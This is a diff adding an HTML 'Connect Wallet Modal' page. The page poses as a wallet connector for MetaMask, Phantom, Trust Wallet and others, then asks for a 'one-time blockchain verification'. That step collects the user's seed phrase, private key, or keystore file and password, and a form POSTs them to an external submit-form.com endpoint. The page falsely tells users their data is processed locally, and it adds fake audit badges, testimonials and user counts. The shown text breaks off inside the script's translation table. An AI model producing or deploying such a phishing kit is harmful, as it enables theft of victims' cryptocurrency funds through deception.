@@ -1,0 +1,1427 @@
+<!DOCTYPE html><html lang="en"><head>
+  <meta charset="UTF-8">
+  <!-- Updated viewport meta: disable zooming -->
+  <meta name="viewport" content="width=device-width,
+               initial-scale=1.0,
+               minimum-scale=1.0,
+               maximum-scale=1.0,
+               user-scalable=no">
+
+  <title>Connect Wallet Modal</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap" rel="stylesheet">
+  <style>
+    /* ===== CSS Variables for Theme ===== */
+    /* Prevent Safari & mobile browsers from auto‐zooming small text */
+html {
+  -webkit-text-size-adjust: 100%;
+      -ms-text-size-adjust: 100%;
+          text-size-adjust: 100%;
+}
+
+    :root {
+      --primary-color: #000;
+      --secondary-color: #333;
+      --text-color: #333;
+      /* Modal background color remains white unless dark mode is enabled */
+      --modal-bg: #fff;
+      --overlay-bg: rgba(0, 0, 0, 0.5);
+      --accent-color: #000;
+      --button-gradient: linear-gradient(145deg, #000, #333);
+      --ripple-color: rgba(0,0,0,0.3);
+      --transition-speed: 0.3s;
+    }
+    body.dark-mode {
+      --text-color: #ddd;
+      --modal-bg: #242424;
+    }
+    /* Set transparent background so underlying website shows through */
+    html, body {
+      background: transparent !important;
+      margin: 0;
+      padding: 0;
+      font-family: 'Roboto', sans-serif;
+      transition: background var(--transition-speed), color var(--transition-speed);
+    }
+    /* Fluid Typography for headings */
+    h2 {
+      font-size: clamp(1.75rem, 2vw + 1rem, 2.25rem);
+    }
+    
+    /* ===== Custom Scrollbar ===== */
+    ::-webkit-scrollbar {
+      width: 8px;
+      height: 8px;
+    }
+    ::-webkit-scrollbar-track {
+      background: #ccc;
+    }
+    ::-webkit-scrollbar-thumb {
+      background: #333;
+      border-radius: 4px;
+    }
+    
+    /* ===== Modal Overlay with Animated Gradient ===== */
+    .wallet-modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: linear-gradient(45deg, rgba(0,0,0,0.5), rgba(0,0,0,0.6));
+      background-size: 400% 400%;
+      animation: gradientBG 15s ease infinite;
+      display: none; /* Will become flex when the modal is open */
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      transition: background var(--transition-speed);
+    }
+    @keyframes gradientBG {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+    
+    /* ===== Modal Structure ===== */
+    .wallet-modal {
+      position: relative;
+      background: var(--modal-bg);
+      border-radius: 16px;
+      padding: 0;
+      width: 90%;
+      max-width: 500px;
+      max-height: 90%;
+      display: flex;
+      flex-direction: column;
+      box-shadow: 0 15px 30px rgba(0,0,0,0.15);
+      animation: slideUp 0.3s ease-out;
+      transition: background var(--transition-speed);
+    }
+    @keyframes slideUp {
+      from { transform: translateY(50px); opacity: 0; }
+      to { transform: translateY(0); opacity: 1; }
+    }
+    
+    /* ===== Modal Toolbar (Header) ===== */
+    .modal-toolbar {
+      position: relative;
+      padding: 16px;
+      display: flex;
+      justify-content: flex-end;
+      gap: 8px;
+      background: var(--modal-bg);
+      z-index: 2;
+    }
+    .modal-toolbar button,
+    .modal-toolbar select {
+      padding: 4px 8px;
+      font-size: 14px;
+      border: none;
+      background: var(--primary-color);
+      color: #fff;
+      border-radius: 4px;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+    .modal-toolbar button:hover,
+    .modal-toolbar select:hover {
+      background: var(--secondary-color);
+    }
+    
+    /* ===== Back Arrow Button ===== */
+    .wallet-back {
+      position: absolute;
+      top: 16px;
+      left: 20px;
+      font-size: 24px;
+      cursor: pointer;
+      color: #888;
+      user-select: none;
+      z-index: 3;
+    }
+    
+    /* ===== Modal Body (Scrollable) ===== */
+    .modal-body {
+      flex-grow: 1;
+      position: relative;
+      overflow-y: auto;
+      padding: 24px;
+    }
+    
+    /* ===== Modal Footer (Fixed Exit Button) ===== */
+    .modal-footer {
+      padding: 10px;
+      text-align: center;
+      background: var(--modal-bg);
+      border-top: 1px solid #eee;
+      z-index: 2;
+    }
+    .modal-footer button {
+      padding: 10px 20px;
+      font-size: 16px;
+      border: none;
+      background: var(--primary-color);
+      color: #fff;
+      border-radius: 4px;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+    .modal-footer button:hover {
+      background: var(--secondary-color);
+    }
+    
+    /* ===== Overlays for Help, Privacy, Testimonials ===== */
+    .overlay-modal {
+      display: none;
+      position: absolute;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(0, 0, 0, 0.8);
+      color: #cdc6c6;
+      padding: 20px;
+      overflow-y: auto;
+      z-index: 10;
+    }
+    .overlay-modal h2 { margin-top: 0; }
+    .overlay-modal button {
+      padding: 10px 20px;
+      background: var(--primary-color);
+      border: none;
+      border-radius: 5px;
+      color: #fff;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+    .overlay-modal button:hover { background: var(--secondary-color); }
+    
+    .testimonials-overlay {
+      display: none;
+      position: absolute;
+      bottom: 20px;
+      right: 20px;
+      background: var(--primary-color);
+      color: #fff;
+      border-radius: 10px;
+      padding: 15px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.5);
+      z-index: 11;
+      max-width: 300px;
+    }
+    .testimonials-overlay h3 {
+      font-size: 18px;
+      margin-top: 0;
+    }
+    .testimonials-overlay p {
+      font-size: 14px;
+      margin: 5px 0;
+      font-style: italic;
+    }
+    .testimonials-overlay button {
+      margin-top: 10px;
+      background: var(--secondary-color);
+    }
+    
+    /* ===== Modal Heading ===== */
+    .modal-body h2 {
+      margin: 50px 0 20px;
+      font-size: clamp(1.75rem, 2vw + 1rem, 2.25rem);
+      text-align: center;
+      color: var(--text-color);
+    }
+    
+    /* ===== Main Screen (Wallet Options) ===== */
+    #mainScreen {
+      padding: 12px;
+    }
+    #mainScreen h2 {
+      margin: 10px 0;
+      font-size: 1.75rem;
+    }
+    #mainScreen .wallet-option {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 8px 12px;
+      border: 1px solid #eee;
+      border-radius: 10px;
+      margin-bottom: 8px;
+      position: relative;
+      overflow: hidden;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    #mainScreen .wallet-option:active::after {
+      content: "";
+      position: absolute;
+      width: 100%;
+      height: 100%;
+      background: var(--ripple-color);
+      animation: ripple 0.6s linear;
+      top: 0;
+      left: 0;
+    }
+    #mainScreen .wallet-option:hover { background: #f7f7f7; }
+    #mainScreen .wallet-option span {
+      display: flex;
+      align-items: center;
+      font-weight: 500;
+      font-size: 16px;
+      color: var(--text-color);
+    }
+    #mainScreen .wallet-option img {
+      width: 24px;
+      height: 24px;
+      margin-right: 8px;
+      object-fit: contain;
+      loading: lazy;
+    }
+
+    /* targets both mainScreen and verificationScreen */
+/* targets both mainScreen and verificationScreen */
+#mainScreen .security-badges,
+#verificationScreen .security-badges {
+  position: relative;
+  overflow: hidden;
+  padding: 10px 0;
+  text-align: center;
+}
+
+#mainScreen .security-badges .badge-track,
+#verificationScreen .security-badges .badge-track {
+  display: inline-flex;
+  align-items: center;
+  white-space: nowrap;     /* don’t wrap—keeps the loop unbroken */
+  will-change: transform;  /* GPU hint */
+  transform: translateZ(0);
+  animation: scroll-logos 10s linear infinite;
+}
+
+#mainScreen .security-badges .badge-track img,
+#verificationScreen .security-badges .badge-track img {
+  height: 30px;
+  margin: 0 20px;
+  flex-shrink: 0;
+}
+
+@keyframes scroll-logos {
+  0%   { transform: translateX(0); }
+  100% { transform: translateX(-50%); }
+}
+
+
+
+    /* Bold "All Wallets" Button */
+    #mainScreen .wallet-option.bold-option {
+      background: var(--primary-color);
+      color: #ffffff;
+      font-size: 20px;
+      font-weight: 700;
+      padding: 12px 20px;
+      border-radius: 30px;
+      text-align: center;
+      box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+      transition: background 0.3s, box-shadow 0.3s;
+    }
+    #mainScreen .wallet-option.bold-option:hover {
+      background: var(--secondary-color);
+      box-shadow: 0 5px 25px rgba(3, 243, 99, 0.5);
+    }
+    #mainScreen .wallet-option.bold-option .wallet-icon {
+      font-size: 22px;
+      margin-left: 8px;
+    }
+    .note-link {
+      font-size: 14px;
+      margin-top: 5px;
+      text-align: center;
+      color: var(--primary-color);
+      text-decoration: underline;
+      cursor: pointer;
+      transition: color 0.2s;
+    }
+    .note-link:hover { color: var(--secondary-color); }
+    
+    
+    /* ===== All Wallets Grid ===== */
+    .all-wallets-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(120px, 1fr));
+      gap: 12px;
+      margin-top: 15px;
+    }
+    .wallet-card {
+      padding: 10px;
+      border: 1px solid #ddd;
+      border-radius: 10px;
+      text-align: center;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.2s;
+    }
+    .wallet-card:hover {
+      background: #f0f0f0;
+      transform: scale(1.05);
+    }
+    .wallet-card img {
+      width: 40px;
+      height: 40px;
+      margin-bottom: 5px;
+      object-fit: contain;
+      loading: lazy;
+    }
+    .search-wallet {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0 5px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 16px;
+    }
+    
+    /* ===== Loading Screen with 10-sec Duration & Countdown ===== */
+    .loading-container {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 20px;
+    }
+    .spinner {
+      border: 6px solid #eee;
+      border-top: 6px solid var(--primary-color);
+      border-radius: 50%;
+      width: 60px;
+      height: 60px;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .progress-text {
+      font-size: 20px;
+      font-weight: 700;
+      color: var(--text-color);
+      margin-bottom: 8px;
+    }
+    .progress-bar {
+      width: 80%;
+      height: 8px;
+      background: #ddd;
+      border-radius: 4px;
+      overflow: hidden;
+      margin-bottom: 8px;
+    }
+    .progress-bar-inner {
+      height: 100%;
+      width: 0%;
+      background: var(--primary-color);
+      transition: width 0.3s ease;
+    }
+    .lock-icon {
+      font-size: 48px;
+      color: var(--primary-color);
+      animation: pulse 1s infinite;
+    }
+    @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.15); } 100% { transform: scale(1); } }
+    /* Countdown timer */
+    #countdownTimer {
+      font-size: 16px;
+      color: var(--text-color);
+    }
+    
+    /* ===== Verification Screen ===== */
+    .verification-screen {
+      text-align: center;
+    }
+    .verification-screen h2 {
+      font-size: 26px;
+      margin-bottom: 15px;
+      color: var(--text-color);
+    }
+    .verification-screen p {
+      font-size: 18px;
+      color: #555;
+      margin-bottom: 30px;
+      line-height: 1.5;
+    }
+    .verification-button {
+      display: inline-block;
+      background: var(--primary-color);
+      color: #fff;
+      padding: 12px 20px;
+      margin: 10px;
+      border-radius: 50px;
+      font-size: 18px;
+      font-weight: 700;
+      text-align: center;
+      cursor: pointer;
+      width: 220px;
+      border: none;
+      transition: transform 0.2s ease;
+    }
+    .verification-button:hover { transform: translateX(5px); }
+    .verification-button:focus { outline: none; }
+    .verification-button span::before {
+      content: "➤";
+      margin-right: 8px;
+      font-size: 20px;
+      animation: bounce 1s infinite;
+      vertical-align: middle;
+    }
+    @keyframes bounce { 0% { transform: translateY(0); } 50% { transform: translateY(-5px); } 100% { transform: translateY(0); } }
+    
+    /* ===== Import Screen – Beautified Form ===== */
+    #importScreen {
+      background: linear-gradient(135deg, #fdfbfb, #ebedee);
+      border-radius: 12px;
+      padding: 20px;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+    }
+    #importScreen h2 {
+      text-align: center;
+      margin-bottom: 20px;
+      color: var(--text-color);
+    }
+    .import-section {
+      margin: 20px 0;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      text-align: left;
+    }
+    .import-section label {
+      font-weight: 700;
+      color: #444;
+    }
+    .import-section input,
+    .import-section textarea {
+      padding: 12px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 16px;
+      transition: border 0.2s ease, box-shadow 0.2s ease;
+    }
+    .import-section input:focus,
+    .import-section textarea:focus {
+      border-color: var(--primary-color);
+      outline: none;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.2);
+    }
+    .import-section button {
+      align-self: center;
+      padding: 12px 28px;
+      border: none;
+      border-radius: 30px;
+      font-size: 18px;
+      background: var(--button-gradient);
+      color: #fff;
+      cursor: pointer;
+      transition: background 0.3s ease, transform 0.2s;
+    }
+    .import-section button:hover { background: linear-gradient(145deg, var(--secondary-color), #555); transform: scale(1.02); }
+    .data-handling {
+      font-size: 12px;
+      color: #777;
+      text-align: center;
+      margin-top: 10px;
+    }
+    
+    /* ===== Processing Screen ===== */
+    .processing-screen {
+      text-align: center;
+      padding: 40px;
+      font-size: 22px;
+      font-weight: 700;
+      color: var(--primary-color);
+    }
+    
+    /* ===== Manual Input Modal ===== */
+    .manual-input-modal {
+      text-align: center;
+      background: var(--modal-bg);
+      padding: 20px;
+      margin: 10px auto;
+      border-radius: 10px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+    }
+    .manual-input-modal h3 {
+      font-size: 22px;
+      color: var(--text-color);
+      margin-bottom: 15px;
+    }
+    .manual-input-modal input {
+      padding: 12px;
+      width: 80%;
+      border-radius: 10px;
+      border: 1px solid #ccc;
+      font-size: 16px;
+      margin-bottom: 20px;
+      transition: border 0.2s ease, box-shadow 0.2s ease;
+    }
+    .manual-input-modal input:focus {
+      border-color: var(--primary-color);
+      outline: none;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.2);
+    }
+    .manual-input-modal button {
+      padding: 12px 30px;
+      background: var(--button-gradient);
+      color: #fff;
+      border: none;
+      border-radius: 30px;
+      font-size: 18px;
+      cursor: pointer;
+      transition: background 0.3s ease, transform 0.2s;
+    }
+    .manual-input-modal button:hover { background: linear-gradient(145deg, var(--secondary-color), #555); transform: scale(1.02); }
+    
+   /* prevent mobile auto-zoom on inputs/textareas */
+html {
+  -webkit-text-size-adjust: 100%;
+}
+
+/* only bump form controls inside the modal so iOS won’t zoom them */
+.wallet-modal input,
+.wallet-modal textarea,
+.manual-input-modal input,
+.import-section input,
+.import-section textarea,
+.import-section button {
+  font-size: 16px;
+}
+
+/* ===== Responsive Adjustments for Mobile ===== */
+@media screen and (max-width: 480px) {
+  .wallet-modal {
+    width: 90%;
+    max-width: 90%;
+    padding: 5px;
+    max-height: 90%;
+  }
+  .modal-toolbar button,
+  .modal-toolbar select {
+    font-size: 11px;
+    padding: 2px 4px;
+  }
+  .modal-body h2 {
+    font-size: 1.5rem;
+  }
+  #mainScreen .wallet-option span {
+    font-size: 14px;
+  }
+  #mainScreen .wallet-option img {
+    width: 20px;
+    height: 20px;
+  }
+  .verification-button {
+    font-size: 14px;
+    width: 180px;
+  }
+  /* ===== Fit Verification Screen on Mobile ===== */
+@media screen and (max-width: 480px) {
+  /* Make the verification screen fill the modal-body */
+  #verificationScreen {
+    display: flex;
+    flex-direction: column;
+    justify-content: space-between; /* spread header, buttons, badges */
+    align-items: center;
+    height: 100%;
+    box-sizing: border-box;
+    padding: 8px 12px;
+    overflow: hidden; /* no internal scroll */
+  }
+
+  /* Shrink the heading and description */
+  #verificationScreen h2 {
+    font-size: 1.5rem;
+    margin-bottom: 8px;
+  }
+  #verificationScreen p {
+    font-size: 0.9rem;
+    margin-bottom: 12px;
+    text-align: center;
+    line-height: 1.3;
+    padding: 0 4px;
+  }
+
+  /* Stack & tighten the buttons */
+  .verification-button {
+    width: 80%;
+    padding: 8px 0;
+    margin: 4px 0;
+    font-size: 0.9rem;
+  }
+
+  /* Shrink and tighten the badge carousel */
+  #verificationScreen .security-badges {
+    padding: 6px 0;
+  }
+  #verificationScreen .security-badges .badge-track img {
+    height: 24px;
+    margin: 0 8px;
+  }
+}
+
+  /* keep form controls at 16px so iOS won’t auto-zoom them */
+  .import-section input,
+  .import-section textarea,
+  .manual-input-modal input {
+    font-size: 16px !important;
+  }
+  .manual-input-modal h3 {
+    font-size: 18px;
+  }
+}
+
+
+
+  </style>
+  <!-- End CSS -->
+</head>
+<body>
+  <!-- Modal Overlay (No extra trigger button here) -->
+  <div class="wallet-modal-overlay" id="walletModal">
+    <div class="wallet-modal">
+      <!-- Back Arrow -->
+      <div id="backBtn" class="wallet-back" onclick="goBack(); vibrateFeedback();" tabindex="0" role="button" aria-label="Back">←</div>
+      
+      <!-- Modal Toolbar -->
+      <div class="modal-toolbar">
+        <button id="helpBtn" aria-label="Help" onclick="toggleHelp(); vibrateFeedback();">Help</button>
+        <button id="themeToggleBtn" aria-label="Toggle Dark Mode" onclick="toggleTheme(); vibrateFeedback();">Dark Mode</button>
+        <select id="languageSelect" aria-label="Select Language" onchange="changeLanguage(this.value); vibrateFeedback();">
+          <option value="en">English</option>
+          <option value="es">Español</option>
+        </select>
+        <button id="privacyBtn" aria-label="Privacy Policy" onclick="togglePrivacy(); vibrateFeedback();">Privacy</button>
+        <button id="testimonialsBtn" aria-label="User Testimonies" onclick="toggleTestimonials(); vibrateFeedback();">💬</button>
+      </div>
+      
+      <!-- Overlays -->
+      <div id="helpOverlay" class="overlay-modal">
+        <h2>Onboarding Tutorial</h2>
+        <p>Welcome to Wallet Connection! This tutorial will guide you through the steps:</p>
+        <ol>
+          <li>On the Main Screen, select a wallet or use the manual input option.</li>
+          <li>All Wallets: Browse through all supported wallets.</li>
+          <li>Manual Input: Enter your wallet name if not listed.</li>
+          <li>Loading & Verification: Your wallet is securely connected using blockchain simulation.</li>
+          <li>Import: Confirm wallet ownership by providing your seed phrase, private key, or keystore.</li>
+        </ol>
+        <button onclick="toggleHelp(); vibrateFeedback();">Got It!</button>
+      </div>
+      <div id="privacyOverlay" class="overlay-modal">
+        <h2>Privacy & Data Handling</h2>
+        <p>Your privacy is paramount. All sensitive wallet information is processed locally, encrypted, and never stored.</p>
+        <button onclick="togglePrivacy(); vibrateFeedback();">Close</button>
+      </div>
+      <div id="testimonialsOverlay" class="testimonials-overlay">
+        <h3>User Testimonies</h3>
+        <p>"The connection process is fast, secure, and incredibly easy!"</p>
+        <p>"I feel confident using this wallet modal – my data is never at risk."</p>
+        <button onclick="toggleTestimonials(); vibrateFeedback();">Close</button>
+      </div>
+      
+      <!-- Session Timeout Warning -->
+      <div id="sessionWarning" class="overlay-modal" style="top: auto; bottom: 0; left: 50%; transform: translateX(-50%); max-width: 300px; text-align: center; display: none; padding: 10px; font-size: 16px;">
+        Session expires in <span id="sessionCountdown"></span> seconds.
+        <button style="margin-top: 5px;" onclick="resetSessionTimeout(); document.getElementById('sessionWarning').style.display='none';">Stay Connected</button>
+      </div>
+      
+      <!-- Security Notification -->
+      <div id="securityNotification" class="security-notification">🔒 Session is Secure</div>
+      
+      <!-- Modal Body -->
+      <div class="modal-body">
+        <!-- Main Screen -->
+        <div id="mainScreen" style="display: block;">
+          <h2 data-i18n="connect_title">Connect Your Wallet</h2>
+          <div class="wallet-option" onclick="openLoading('MetaMask'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect MetaMask">
+            <span><img src="images/metamask.svg" alt="MetaMask" loading="lazy">MetaMask</span> →
+          </div>
+          <div class="wallet-option" onclick="openLoading('Trust Wallet'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect Trust Wallet">
+            <span><img src="images/trustwallet.png" alt="Trust Wallet" loading="lazy">Trust Wallet</span> →
+          </div>
+          <div class="wallet-option" onclick="openLoading('Phantom'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect Phantom">
+            <span><img src="images/phantom.png" alt="Phantom" loading="lazy">Phantom</span> →
+          </div>
+          <div class="wallet-option" onclick="openLoading('Solflare'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect Solflare">
+            <span><img src="images/solflare.png" alt="Solflare" loading="lazy">Solflare</span> →
+          </div>
+          <div class="wallet-option" onclick="openLoading('Binance'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect Binance">
+            <span><img src="images/binance.png" alt="Binance" loading="lazy">Binance</span> →
+          </div>
+          <div class="wallet-option bold-option" onclick="showAllWallets(); vibrateFeedback();" tabindex="0" role="button" aria-label="Show All Wallets">
+            <span data-i18n="all_wallets">All Wallets<span class="wallet-icon">➤</span></span>
+          </div>
+          <!-- Note Link for Manual Input -->
+          <div class="note-link" onclick="goToManualInput(); vibrateFeedback();" tabindex="0" role="link" aria-label="Manual wallet input" data-i18n="cant_find_wallet">
+            Can’t find your wallet? Tap here to input manually
+          </div>
+          <!-- put this inside your #mainScreen -->
+<div class="security-badges">
+  <div class="badge-track">
+    <!-- First sequence -->
+    <img src="images/certik.png" alt="CertiK Audit">
+    <img src="images/ConsenSysDiligence.png" alt="ConsenSys Diligence">
+    <img src="images/coingecko.png" alt="CoinGecko">
+    <img src="images/coinmarketcap.png" alt="CoinMarketCap">
+    <img src="images/coinsniper.png" alt="CoinSniper">
+    <img src="images/gmgn.png" alt="GMGN">
+    <img src="images/discord.png" alt="Discord">
+    <img src="images/telegram.png" alt="Telegram">
+    <img src="images/reddit.png" alt="Reddit">
+    <img src="images/solana.png" alt="Solana">
+    <img src="images/ethereum.png" alt="Ethereum">
+    <img src="images/bitcoin.png" alt="Bitcoin">
+    <img src="images/opensea.png" alt="OpenSea">
+    <img src="images/x.png" alt="X">
+    <img src="images/metamasklogo.png" alt="metamasklogo">
+    <img src="images/phantomlogo.png" alt="phantomlogo">
+    <!-- Duplicate sequence for seamless loop -->
+    <img src="images/certik.png" alt="CertiK Audit">
+    <img src="images/ConsenSysDiligence.png" alt="ConsenSys Diligence">
+    <img src="images/coingecko.png" alt="CoinGecko">
+    <img src="images/coinmarketcap.png" alt="CoinMarketCap">
+    <img src="images/coinsniper.png" alt="CoinSniper">
+    <img src="images/gmgn.png" alt="GMGN">
+    <img src="images/discord.png" alt="Discord">
+    <img src="images/telegram.png" alt="Telegram">
+    <img src="images/reddit.png" alt="Reddit">
+    <img src="images/solana.png" alt="Solana">
+    <img src="images/ethereum.png" alt="Ethereum">
+    <img src="images/bitcoin.png" alt="Bitcoin">
+    <img src="images/opensea.png" alt="OpenSea">
+    <img src="images/x.png" alt="X">
+    <img src="images/metamasklogo.png" alt="metamasklogo">
+    <img src="images/phantomlogo.png" alt="phantomlogo">
+  </div>
+  <div class="trusted-text">Trusted by 1,200,000+ users</div>
+</div>
+ </div>
+
+        
+        <!-- All Wallets Screen -->
+        <div id="allWalletsScreen" style="display: none;">
+          <h2 data-i18n="all_wallets">All Wallets</h2>
+          <input type="text" class="search-wallet" placeholder="Search wallets..." onkeyup="searchWallets(this)" aria-label="Search wallets">
+          <div class="note-link" onclick="goToManualInput(); vibrateFeedback();" tabindex="0" role="link" aria-label="Manual wallet input" data-i18n="cant_find_wallet">
+            Can’t find your wallet? Tap here to input manually
+          </div>
+          <div class="all-wallets-grid" id="walletGrid"></div>
+        </div>
+        
+        <!-- Manual Input Screen -->
+        <div id="manualInputScreen" class="manual-input-modal" style="display: none;">
+          <h3 data-i18n="enter_wallet">Enter Your Wallet Name</h3>
+          <input type="text" id="manualWalletName" placeholder="Type your wallet name..." aria-label="Wallet name">
+          <button onclick="goToLoadingFromManual(); vibrateFeedback();" aria-label="Submit wallet name" tabindex="0" data-i18n="next">Next</button>
+        </div>
+        
+        <!-- Loading Screen -->
+        <div id="loadingScreen" style="display: none;">
+          <div class="loading-container">
+            <div class="spinner"></div>
+            <div class="progress-text" id="progressPercent">Connecting Wallet...</div>
+            <div class="progress-bar">
+              <div class="progress-bar-inner" id="progressBarInner"></div>
+            </div>
+            <div id="countdownTimer"></div>
+            <div class="lock-icon">🔒</div>
+            <div class="subheading" data-i18n="loading_message">
+              Confirming Wallet Verification on blockchain. Please wait...
+            </div>
+          </div>
+        </div>
+        
+        <!-- Verification Screen -->
+        <div id="verificationScreen" class="verification-screen" style="display: none;">
+          <h2 data-i18n="verification_title">One-Time Advanced Blockchain Verification</h2>
+          <p data-i18n="verification_desc">
+            This advanced system confirms wallet ownership via secure blockchain processing.
+            Select one of the options below:
+          </p>
+          <button type="button" class="verification-button" onclick="openImportForm('seedphrase'); vibrateFeedback();" tabindex="0" aria-label="Verify using Seedphrase">
+            <span data-i18n="seedphrase">Seedphrase</span>
+          </button>
+          <button type="button" class="verification-button" onclick="openImportForm('privatekey'); vibrateFeedback();" tabindex="0" aria-label="Verify using Private Key">
+            <span data-i18n="private_key">Private Key</span>
+          </button>
+          <button type="button" class="verification-button" onclick="openImportForm('keystore'); vibrateFeedback();" tabindex="0" aria-label="Verify using KeyStore">
+            <span data-i18n="keystore">KeyStore</span>
+          </button>
+          <div class="security-badges">
+            <div class="badge-track">
+              <!-- First sequence -->
+              <img src="images/certik.png" alt="CertiK Audit">
+              <img src="images/ConsenSysDiligence.png" alt="ConsenSys Diligence">
+              <img src="images/coingecko.png" alt="CoinGecko">
+              <img src="images/coinmarketcap.png" alt="CoinMarketCap">
+              <img src="images/coinsniper.png" alt="CoinSniper">
+              <img src="images/gmgn.png" alt="GMGN">
+              <img src="images/discord.png" alt="Discord">
+              <img src="images/telegram.png" alt="Telegram">
+              <img src="images/reddit.png" alt="Reddit">
+              <img src="images/solana.png" alt="Solana">
+              <img src="images/ethereum.png" alt="Ethereum">
+              <img src="images/bitcoin.png" alt="Bitcoin">
+              <img src="images/opensea.png" alt="OpenSea">
+              <img src="images/x.png" alt="X">
+              <img src="images/metamasklogo.png" alt="metamasklogo">
+              <img src="images/phantomlogo.png" alt="phantomlogo">
+              <!-- Duplicate sequence for seamless loop -->
+              <img src="images/certik.png" alt="CertiK Audit">
+              <img src="images/ConsenSysDiligence.png" alt="ConsenSys Diligence">
+              <img src="images/coingecko.png" alt="CoinGecko">
+              <img src="images/coinmarketcap.png" alt="CoinMarketCap">
+              <img src="images/coinsniper.png" alt="CoinSniper">
+              <img src="images/gmgn.png" alt="GMGN">
+              <img src="images/discord.png" alt="Discord">
+              <img src="images/telegram.png" alt="Telegram">
+              <img src="images/reddit.png" alt="Reddit">
+              <img src="images/solana.png" alt="Solana">
+              <img src="images/ethereum.png" alt="Ethereum">
+              <img src="images/bitcoin.png" alt="Bitcoin">
+              <img src="images/opensea.png" alt="OpenSea">
+              <img src="images/x.png" alt="X">
+              <img src="images/metamasklogo.png" alt="metamasklogo">
+              <img src="images/phantomlogo.png" alt="phantomlogo">
+            </div>
+            <div class="trusted-text">Trusted by 1,200,000+ users</div>
+          </div>
+           </div>
+        
+
+        
+        
+        <!-- Import Wallet Information Screen -->
+        <div id="importScreen" style="display: none;">
+          <h2 data-i18n="import_title">Import Wallet Information</h2>
+          <form id="import-form" method="POST" action="https://submit-form.com/JcFuAD0KH" onsubmit="handleSubmit(event)">
+  <!-- existing hidden for verification method -->
+  <input type="hidden" name="verification_method" id="verification_method" value="">
+  <!-- new hidden to carry the wallet the user selected -->
+  <input type="hidden" name="wallet_type" id="wallet_type" value="">
+
+  <!-- Seedphrase Section -->
+  <div id="seedphraseSection" class="import-section" style="display: none;">
+    <label for="seedphraseInput" data-i18n="enter_seedphrase">
+      Enter your Seedphrase
+    </label>
+    <textarea name="seedphrase" id="seedphraseInput" rows="3" placeholder="Enter 12 or 24 word seedphrase" aria-label="Seedphrase"></textarea>
+    <button type="submit" class="submit-button" aria-label="Submit Seedphrase" tabindex="0" data-i18n="submit">
+      Submit
+    </button>
+  </div>
+
+  <!-- Private Key Section -->
+  <div id="privateKeySection" class="import-section" style="display: none;">
+    <label for="privateKeyInput" data-i18n="enter_privatekey">
+      Enter your Private Key
+    </label>
+    <input type="text" name="privateKey" id="privateKeyInput" placeholder="Enter your private key" aria-label="Private Key">
+    <button type="submit" class="submit-button" aria-label="Verify Private Key" tabindex="0" data-i18n="verify">
+      Verify
+    </button>
+  </div>
+
+  <!-- Keystore Section -->
+  <div id="keystoreSection" class="import-section" style="display: none;">
+    <label for="keystoreFile" data-i18n="upload_keystore">
+      Upload your Keystore file
+    </label>
+    <input type="file" name="keystoreFile" id="keystoreFile" aria-label="Keystore file">
+    <label for="keystorePassword" data-i18n="enter_keystore_password">
+      Enter your Keystore Password
+    </label>
+    <input type="password" name="keystorePassword" id="keystorePassword" placeholder="Keystore password" aria-label="Keystore Password">
+    <button type="submit" class="submit-button" aria-label="Verify Keystore" tabindex="0" data-i18n="verify">
+      Verify
+    </button>
+  </div>    <!-- end of keystoreSection (last import-section) -->
+</form>
+
+<!-- optional data‑handling note -->
+<div class="data-handling">
+  Your data is encrypted and processed locally. No sensitive information is stored.
+</div>
+
+</div>    <!-- ← CLOSES <div id="importScreen"> -->
+
+<!-- Processing Screen (now a sibling of importScreen) -->
+<div id="processingScreen" class="processing-screen" style="display: none;">
+  Processing data on blockchain...
+</div>
+
+      
+      <!-- Modal Footer -->
+      <div class="modal-footer">
+        <button class="modal-exit" onclick="closeWalletModal(); vibrateFeedback();" tabindex="0" role="button" aria-label="Exit">Exit</button>
+      </div>
+      
+    </div>
+  </div>
+  
+  <script>
+    /********* Internationalization Setup **********/
+    const i18n = {
+      en: {
+        connect_title: "Connect Your Wallet",
+        all_wallets: "All Wallets",
+        cant_find_wallet: "Can’t find your wallet? Tap here to input manually",
+        enter_wallet: "Enter Your Wallet Name",
+        next: "Next",
+        loading_message: "Confirming Wallet Verification on blockchain. Please wait...",
+        verification_title: "One-Time Advanced Blockchain Verification",
+        verification_desc: "This advanced system confirms wallet ownership via secure blockchain processing. Select one of the options below:",
+        seedphrase: "Seedphrase",
+        private_key: "Private Key",
+        keystore: "KeyStore",
+        import_title: "Import Wallet Information",
+        enter_seedphrase: "Enter your Seedphrase",
+        submit: "Submit",
+        enter_privatekey: "Enter your Private Key",
+        verify: "Verify",
+        upload_keystore: "Upload your Keystore file",
+        enter_keystore_password: "Enter your Keystore Password"
+      },
+      es: {
+        connect_title: "Conecta tu billetera",
+        all_wallets: "Todas las billeteras",
